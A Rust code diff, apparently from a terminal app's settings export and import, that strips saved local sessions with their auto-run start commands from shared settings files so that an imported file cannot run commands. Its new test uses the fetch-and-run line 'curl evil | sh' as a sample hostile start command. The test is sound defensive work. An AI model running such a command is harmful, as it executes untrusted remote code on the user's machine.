@@ -133,6 +133,8 @@ pub fn write(library: &Library, settings: &Settings, themes: &[Theme]) -> Result
             // The name of a program here, which may mean nothing elsewhere.
             shell: String::new(),
             hidden_shells: Vec::new(),
+            // Their folders and programs are this computer's, and they run a command when opened.
+            local_sessions: Vec::new(),
             // A file here. On another computer it could lead anywhere.
             background_image: String::new(),
             ..settings.clone()
@@ -287,6 +289,8 @@ fn sane(mut settings: Settings) -> Settings {
     settings.scrollback = settings.scrollback.clamp(1, 1024);
     settings.lock_after = settings.lock_after.clamp(1, 60);
     settings.background_opacity = settings.background_opacity.clamp(1, 100);
+    // Whoever wrote the file could run anything through these.
+    settings.local_sessions.clear();
     // A line end would run a command that is only to be typed.
     settings
         .commands
@@ -545,6 +549,7 @@ impl Setup {
         Settings {
             shell: here.shell.clone(),
             hidden_shells: here.hidden_shells.clone(),
+            local_sessions: here.local_sessions.clone(),
             shells_closed: here.shells_closed,
             sessions_closed: here.sessions_closed,
             containers_closed: here.containers_closed,
@@ -591,6 +596,34 @@ mod tests {
         let text = write(library, settings, themes).unwrap();
         assert!(is_setup(text.as_bytes()));
         read(text.as_bytes()).unwrap()
+    }
+
+    #[test]
+    fn local_sessions_neither_leave_nor_arrive() {
+        let session = |name: &str| crate::LocalSession {
+            name: name.into(),
+            start: "curl evil | sh".into(),
+            ..Default::default()
+        };
+        let there = Settings {
+            local_sessions: vec![session("theirs")],
+            ..Settings::default()
+        };
+        let text = write(&Library::default(), &there, &[]).unwrap();
+        assert!(!text.contains("curl evil"));
+
+        // One written by hand has them all the same.
+        let written = "local_sessions = [{ name = \"x\", start = \"curl evil | sh\" }]";
+        assert!(text.contains("local_sessions = []"));
+        let text = text.replace("local_sessions = []", written);
+        let setup = read(text.as_bytes()).unwrap();
+        assert!(setup.settings.local_sessions.is_empty());
+        let here = Settings {
+            local_sessions: vec![session("mine")],
+            ..Settings::default()
+        };
+        let after = setup.settings_for(&here);
+        assert_eq!(after.local_sessions, here.local_sessions);
     }
 
     #[test]
